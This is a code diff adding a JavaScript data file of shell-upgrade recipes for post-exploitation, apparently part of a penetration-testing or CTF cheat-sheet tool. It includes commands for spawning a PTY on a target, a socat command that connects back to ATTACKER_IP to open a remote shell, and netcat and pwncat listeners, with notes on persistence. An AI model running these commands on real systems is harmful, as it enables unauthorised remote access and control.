@@ -1,0 +1,75 @@
+export const TTY_UPGRADES = [
+  {
+    id: 'python3-pty',
+    name: 'Python 3 PTY',
+    description: 'Spawn a PTY with Python 3 — most reliable method.',
+    os: ['linux', 'macos'],
+    steps: [
+      { label: 'Spawn PTY on target', cmd: `python3 -c 'import pty;pty.spawn("/bin/bash")'` },
+      { label: 'Background the shell (run on your machine)', cmd: 'Ctrl + Z' },
+      { label: 'Fix your local terminal', cmd: 'stty raw -echo; fg' },
+      { label: 'Reset and set TERM', cmd: 'reset\nexport TERM=xterm\nexport SHELL=bash' },
+      { label: 'Match your terminal size (check with: stty size)', cmd: 'stty rows 38 cols 116' },
+    ],
+    notes: 'After step 3, the shell looks frozen — type "reset" and hit Enter anyway.',
+  },
+  {
+    id: 'python2-pty',
+    name: 'Python 2 PTY',
+    description: 'Same as Python 3 but with the python binary.',
+    os: ['linux', 'macos'],
+    steps: [
+      { label: 'Spawn PTY on target', cmd: `python -c 'import pty;pty.spawn("/bin/bash")'` },
+      { label: 'Background the shell', cmd: 'Ctrl + Z' },
+      { label: 'Fix your local terminal', cmd: 'stty raw -echo; fg' },
+      { label: 'Reset and set TERM', cmd: 'reset\nexport TERM=xterm' },
+    ],
+    notes: 'Use "python" instead of "python3". Check availability: which python',
+  },
+  {
+    id: 'script-pty',
+    name: 'script Utility',
+    description: 'Use the script command — available even without Python.',
+    os: ['linux', 'macos'],
+    steps: [
+      { label: 'Spawn PTY using script', cmd: 'script /dev/null -c bash' },
+      { label: 'Background the shell', cmd: 'Ctrl + Z' },
+      { label: 'Fix your local terminal', cmd: 'stty raw -echo; fg' },
+      { label: 'Reset', cmd: 'reset' },
+    ],
+    notes: 'script is available on nearly all Unix systems. Great fallback.',
+  },
+  {
+    id: 'socat-upgrade',
+    name: 'Socat Full PTY',
+    description: 'Socat gives the best shell quality — no upgrade steps needed.',
+    os: ['linux', 'macos'],
+    steps: [
+      { label: 'Start socat listener on your machine', cmd: 'socat file:`tty`,raw,echo=0 tcp-listen:4444' },
+      { label: 'On target — connect back with full PTY', cmd: `socat exec:'bash -li',pty,stderr,setsid,sigint,sane tcp:ATTACKER_IP:4444` },
+    ],
+    notes: 'If socat is on target, this is the fastest path to a full interactive shell.',
+  },
+  {
+    id: 'rlwrap-quick',
+    name: 'rlwrap (Quick Fix)',
+    description: 'Not a real PTY but adds readline — history, arrows, Ctrl+W.',
+    os: ['linux', 'macos'],
+    steps: [
+      { label: 'Start listener with rlwrap (before connecting)', cmd: 'rlwrap nc -lvnp PORT' },
+    ],
+    notes: 'Ctrl+L still does not clear screen. Tab completion and job control still missing.',
+  },
+  {
+    id: 'pwncat-auto',
+    name: 'pwncat-cs (Automatic)',
+    description: 'pwncat automatically upgrades the shell and adds file transfer.',
+    os: ['linux', 'macos'],
+    steps: [
+      { label: 'Start pwncat listener', cmd: 'pwncat-cs -lp PORT' },
+      { label: 'Send your reverse shell payload to target', cmd: '(any reverse shell)' },
+      { label: 'pwncat auto-upgrades to PTY', cmd: '(automatic — no action needed)' },
+    ],
+    notes: 'pwncat adds upload/download, persistence, and local/remote port forwarding.',
+  },
+];
